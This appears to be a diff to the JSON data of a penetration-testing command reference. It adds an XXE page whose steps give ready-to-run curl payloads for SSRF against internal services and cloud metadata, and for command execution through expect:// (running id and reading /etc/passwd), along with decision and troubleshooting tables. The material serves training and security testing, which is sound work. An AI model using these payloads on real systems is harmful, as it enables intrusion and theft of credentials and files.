+      },
+      {
+       "type": "step",
+       "id": "xxe-05",
+       "n": "05",
+       "title": "Turn XXE into SSRF",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://127.0.0.1:8080/\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><root>&xxe;</root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an internal service response, a cloud metadata document, or a different error for open vs closed ports.",
+        "decision": "internal content returns → enumerate the internal service. Errors differ by port → blind port scan through the parser.",
+        "next": "the internal service page or cloud credential abuse.",
+        "mistake": "using only `file://`. `http://`, `https://`, and `ftp://` turn XXE into SSRF and often reach further than the filesystem.",
+        "evidence": "the internal URL, the response, and the reachable service."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xxe-06",
+       "n": "06",
+       "title": "Try code execution",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"expect://id\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"expect://cat${IFS}/etc/passwd\">]><root>&xxe;</root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the `expect` PHP extension is loaded and `expect://` is allowed. This executes commands on the target; lab use only.",
+        "lookFor": "`uid=` in the response.",
+        "decision": "execution works → capture proof and stop. `expect://` is unsupported → XXE remains a file-read/SSRF finding; report that impact.",
+        "next": "local enumeration from the web user.",
+        "mistake": "assuming `expect` is installed. It is not part of a default PHP build; check `phpinfo()` or the module list first.",
+        "evidence": "the payload and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Entity expands",
+         "Read a file (Step 02)",
+         "Stop at `ENTITY_PING`"
+        ],
+        [
+         "Response reflects file",
+         "Read source and keys (Step 03)",
+         "Only read `/etc/passwd`"
+        ],
+        [
+         "No reflection",
+         "Blind DTD (Step 04)",
+         "Keep sending direct entities"
+        ],
+        [
+         "`file://` blocked",
+         "Try `http://` (Step 05)",
+         "Assume XXE is dead"
+        ],
+        [
+         "Internal HTTP responds",
+         "Enumerate it (Step 05)",
+         "Treat it as a web bug only"
+        ],
+        [
+         "`expect://` works",
+         "Prove `id` and stop (Step 06)",
+         "Run destructive commands"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Payload rejected as invalid XML",
+         "Unescaped characters",
+         "Base64 the file through `php://filter`"
+        ],
+        [
+         "Entity shows literally",
+         "Entities disabled",
+         "Try `XInclude` or a different endpoint"
+        ],
+        [
+         "No response change",
+         "Blind parser",
+         "Use an external DTD callback"
+        ],
+        [
+         "`Content-Type` error",
+         "Endpoint expects JSON",
+         "Send both `application/xml` and a JSON body"
+        ],
+        [
+         "Callback never arrives",
+         "Egress filtered",
+         "Try an internal URL or another protocol"
+        ],
+        [
+         "`expect://` fails",
+         "Module not loaded",
+         "Report file read instead"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The XML endpoint and the content type accepted.",
+        "The entity that expanded and the parser behaviour (file, SSRF, blind).",
+        "Every file read or internal URL reached.",
+        "The callback URL and exfiltrated data for blind XXE.",
+        "Any command execution output."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`, `man python3`.",
+        "OWASP XXE prevention:",
+        "PortSwigger XXE:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl` and `python3`. No target was contacted, so every step is **Documented**. Parser configuration, egress, and the `expect` extension are environment dependent; Steps 04–06 are **Conditional** or **Advanced** and can move data out of the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 7
+  },
+  {
    "id": "4011e51238b581e089f0d5627050ff81",
    "slug": "exploit-research",
    "title": "Exploit Research & Payload Handling — Complete Command Reference",
@@ -30271,7 +31401,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "293"
+         "311"
         ]
        ]
       },
@@ -30818,7 +31948,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -30836,7 +31966,7 @@
          "Kali / Linux",
          "user",
          "Checked on 2.1.0-dev. -s hides connection errors and exits 0 with no hits, so do not use it blind.",
-         "Directory & Virtual Host Enumeration, HTTP & HTTPS"
+         "Directory & Virtual Host Enumeration, HTTP & HTTPS, File Upload, IDOR"
         ],
         [
          "**Gobuster**",
@@ -31283,7 +32413,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**rlwrap**",
@@ -31855,6 +32985,18 @@
    "label": "Command Injection"
   },
   {
+   "id": "upload",
+   "label": "File Upload"
+  },
+  {
+   "id": "idor",
+   "label": "IDOR"
+  },
+  {
+   "id": "xxe",
+   "label": "XXE"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -31960,9 +33102,9 @@
    "icon": "🕸️",
    "order": 40,
    "description": "The web surface in the order you meet it: directories, logins, injection, file handling and the app that is already installed.",
-   "pageCount": 5,
-   "stepCount": 42,
-   "commandCount": 46
+   "pageCount": 8,
+   "stepCount": 60,
+   "commandCount": 65
   },
   {
    "id": "exploitation",
